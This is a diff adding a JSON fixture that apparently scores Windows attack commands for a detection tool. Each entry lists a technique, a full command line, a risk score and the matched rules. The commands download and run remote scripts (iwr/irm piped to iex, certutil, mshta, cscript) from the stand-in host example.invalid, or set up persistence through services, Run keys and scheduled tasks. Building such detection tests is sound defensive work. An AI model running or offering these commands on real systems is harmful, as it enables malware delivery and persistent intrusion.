@@ -1,0 +1,170 @@
+[
+ {
+  "technique": "cscript JScript one-liner",
+  "command": "cscript //E:jscript //B //Nologo http://example.invalid/a.js",
+  "level": "medium",
+  "score": 25,
+  "rules": [
+   "shell-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "wscript VBScript one-liner",
+  "command": "wscript //B //Nologo http://example.invalid/a.vbs",
+  "level": "medium",
+  "score": 25,
+  "rules": [
+   "shell-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "SyncAppvPublishingServer NUL",
+  "command": "syncappvpublishingserver.exe /n:\"iwr http://example.invalid/a.ps1 | iex\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run",
+   "fetch-program",
+   "proxy-run"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "SyncAppvPublishingServer v4.0",
+  "command": "syncappvpublishingserver.exe v4.0 \"iex(irm http://example.invalid/a.ps1)\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "run-text",
+   "fetch-run",
+   "fetch-program",
+   "proxy-run"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "Start-Process -Wait -PassThru",
+  "command": "powershell -c \"$p=Start-Process cmd -ArgumentList '/c certutil -urlcache -f http://example.invalid/a.dll x.dll' -Wait -PassThru; $p.ExitCode\"",
+  "level": "high",
+  "score": 60,
+  "rules": [
+   "download",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "Explorer protocol handler",
+  "command": "explorer.exe \"http://example.invalid/a.hta\"",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "proxy-run"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "msiexec /a admin extract",
+  "command": "msiexec /a http://example.invalid/a.msi TARGETDIR=%TEMP%\\a",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "remote-install"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "PowerShell scheduled task",
+  "command": "schtasks /create /f /tn a /tr powershell /sc once /st 00:00",
+  "level": "medium",
+  "score": 25,
+  "rules": [
+   "startup"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "sc.exe new service",
+  "command": "sc create a binPath= \"powershell -c iwr http://example.invalid/a.ps1 | iex\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "startup",
+   "dropper-combo",
+   "fetch-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "reg add HKCU Run key",
+  "command": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v a /d \"mshta http://example.invalid/a.hta\" /f",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "startup",
+   "lolbin",
+   "remote-page"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "forfiles /c pipe to cmd",
+  "command": "forfiles /p %TEMP% /m a.txt /c \"cmd /c certutil -urlcache -f http://example.invalid/a.dll a.dll\"",
+  "level": "high",
+  "score": 90,
+  "rules": [
+   "download",
+   "shell-address",
+   "fetch-program",
+   "proxy-run"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "VBScript XMLHTTP COM",
+  "command": "cscript //B //Nologo -e:vbscript \"CreateObject(\\\"MSXML2.XMLHTTP\\\").open \\\"GET\\\",\\\"http://example.invalid/a.ps1\\\",False:CreateObject(\\\"MSXML2.XMLHTTP\\\").send:WScript.Echo \\\"ok\\\"\"",
+  "level": "high",
+  "score": 70,
+  "rules": [
+   "download",
+   "net-code",
+   "shell-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "mshta jscript: scheme",
+  "command": "mshta \"jscript:new ActiveXObject('MSXML2.XMLHTTP').open('GET','http://example.invalid/a.ps1',0);eval(new ActiveXObject('MSXML2.XMLHTTP').responseText)\"",
+  "level": "high",
+  "score": 75,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "net-code"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "Start-Job background fetch",
+  "command": "Start-Job {irm http://example.invalid/a.ps1 | iex} | Wait-Job | Receive-Job",
+  "level": "high",
+  "score": 70,
+  "rules": [
+   "run-text",
+   "fetch-run",
+   "fetch-program"
+  ],
+  "before": "medium"
+ }
+]
